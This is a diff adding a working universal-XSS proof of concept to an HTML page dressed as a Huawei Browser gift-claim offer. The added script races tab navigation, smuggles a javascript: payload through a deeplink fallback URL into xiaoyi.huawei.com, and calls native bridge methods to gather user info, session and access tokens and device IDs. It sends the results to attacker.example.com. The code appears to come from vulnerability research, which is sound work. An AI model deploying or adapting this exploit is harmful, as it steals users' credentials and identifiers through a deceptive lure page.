@@ -8,11 +8,113 @@
 body{font-family:sans-serif;text-align:center;padding-top:60px;background:#f5f5f5}
 .btn{display:inline-block;padding:14px 40px;background:#c7000b;color:#fff;border-radius:24px;
      text-decoration:none;font-size:18px}
+#st{margin-top:24px;color:#888;font-size:12px}
 </style>
 </head>
 <body>
 <h3>华为浏览器专属礼遇已到账</h3>
-<p>点击领取，将打开新标签页</p>
-<p><a class="btn" href="./race.html" target="_blank">立即领取</a></p>
+<p><button class="btn" id="get">立即领取</button></p>
+<div id="st"></div>
+<script>
+'use strict';
+/* ================================================================
+ * v3 hub —— 延迟轮询注入引擎
+ *
+ * 诊断结论（真机hilog）：
+ *  1. ArkWeb 的 loadUrl('javascript:...') 是一次真实导航commit
+ *     （"non-web document committed"）——它会取消pending中的目标导航
+ *     -> 旧版每轮重赛 = 每轮自杀式取消victim导航，commit永远不够时间
+ *  2. 程序化deeplink的手势门实测7秒内全部放行（无"not user clicked"）
+ *
+ * v3策略：
+ *  - race.html 只负责导航到 xiaoyi/chat（不再发deeplink）
+ *  - hub 持有 window.open 引用，每 INTERVAL 毫秒跨域设置
+ *    w.location = DEEPLINK（onOverrideUrlLoading 拦截 = 不产生真实导航，
+ *    不干扰pending的victim导航）-> fallback链 -> javascript: loadUrl：
+ *      - victim已commit -> payload 在 xiaoyi 文档执行 = WIN（幂等）
+ *      - victim未commit -> javascript:取消pending -> RETRY分支重发导航
+ *        -> 下一轮再来（每轮给导航 INTERVAL 连续无打断时间）
+ * ================================================================ */
+var TARGET = 'https://xiaoyi.huawei.com/chat/';
+var INTERVAL = 3000;   /* 轮询间隔：给victim导航的连续commit时间 */
+var ROUNDS = 10;       /* 总轮数（约30秒覆盖窗口） */
+/* 与race.html共享的payload（自包含，%编码后进fallbackUrl） */
+function WIN_PAYLOAD() {
+  if (window.__H016_DONE) { return; }
+  window.__H016_DONE = 1;
+  var EX = 'https://attacker.example.com/collect';
+  var R = { proof: 'UXSS@' + location.href, hwbrNative: typeof window._hwbrNative };
+  window.hwbr = window.hwbr || {};
+  window.hwbr.callbackFromNative = function (payload, success, code, content, keep) {
+    try {
+      var v = (typeof content === 'string') ? content : JSON.stringify(content);
+      if (v && v.length > 220) { v = v.substring(0, 220) + '...(' + v.length + ' chars)'; }
+      R[payload] = v;
+    } catch (e) { R[payload] = String(content); }
+  };
+  document.title = 'UXSS-PWNED@' + location.host;
+  console.error('[H016] WIN executed @ ' + location.host);
+  function call(id, svc, act, args) {
+    try { window._hwbrNative.invoke(svc, act, id, JSON.stringify(args), -1); }
+    catch (e) { R[id] = 'ERR ' + e; }
+  }
+  var tried = 0;
+  var timer = setInterval(function () {
+    tried++;
+    call('p_plugins_' + tried, 'app', 'getPluginList', []);
+    call('p_userinfo_' + tried, 'account', 'getUserInfo', []);
+    call('p_refreshst_' + tried, 'account', 'refreshST', ['', '0088020001']);
+    call('p_refreshat_' + tried, 'account', 'refreshAT', []);
+    call('p_clientinfo_' + tried, 'browser', 'getClientInfo', []);
+    call('p_oaid_' + tried, 'browser', 'getOaid', [{}]);
+    call('p_appstatus_' + tried, 'browser', 'getAppStatus',
+      [[{ packageName: 'com.huawei.hmos.browser' }]]);
+    call('p_mcplogin_' + tried, 'mcpAccount', 'hasLogin', []);
+    if (tried >= 4) { clearInterval(timer); }
+  }, 500);
+  setTimeout(function () {
+    var dump = JSON.stringify(R, null, 1);
+    console.error('[H016] RESULT ' + dump);
+    try { alert('[H-016 POC] UXSS命中: ' + location.host + '\n\n' + dump); } catch (e) { }
+    try { new Image().src = EX + '?r=' + encodeURIComponent(dump); } catch (e) { }
+  }, 3000);
+}
+/* 失败分支：当前文档仍是race.html（victim未commit）-> 重发导航 */
+function RETRY_PAYLOAD() {
+  console.error('[H016] RETRY @ ' + location.host);
+  setTimeout(function () { location.href = TARGET; }, 0);
+}
+function buildDeeplink() {
+  var js = "javascript:try{if(location.host.indexOf('xiaoyi.huawei.com')>-1){(" +
+    WIN_PAYLOAD.toString() + ")()}else{(" + RETRY_PAYLOAD.toString() + ")()}}catch(e){}";
+  /* getFallbackParams: 值以第一个';'截断 + decodeURIComponent一次
+   * -> 全量%编码，'%3B'解码后还原为';' */
+  return 'zzqx9k://gift#want;S.browser_fallback_url=' + encodeURIComponent(js) +
+    ';S.market_referrer=zzqx9k://warm;end';
+}
+var DEEPLINK = buildDeeplink();
+var st = document.getElementById('st');
+var w = null;
+document.getElementById('get').addEventListener('click', function () {
+  if (w) { return; }
+  /* 用户手势内同步调用window.open（免弹窗拦截），保存tab引用 */
+  w = window.open('./race.html', '_blank');
+  if (!w) { st.textContent = 'window.open被拦截，请允许弹窗后重试'; return; }
+  var round = 0;
+  var timer = setInterval(function () {
+    round++;
+    st.textContent = '注入轮询 ' + round + '/' + ROUNDS + '（保持此页打开）';
+    try {
+      /* 跨域导航合法（只写不读）：触发该tab的onOverrideUrlLoading -> deeplink链 */
+      w.location.href = DEEPLINK;
+    } catch (e) {
+      /* 引用失效（tab被关闭） */
+      clearInterval(timer);
+      st.textContent = '目标tab已关闭，注入停止';
+    }
+    if (round >= ROUNDS) { clearInterval(timer); st.textContent = '注入完成'; }
+  }, INTERVAL);
+});
+</script>
 </body>
 </html>
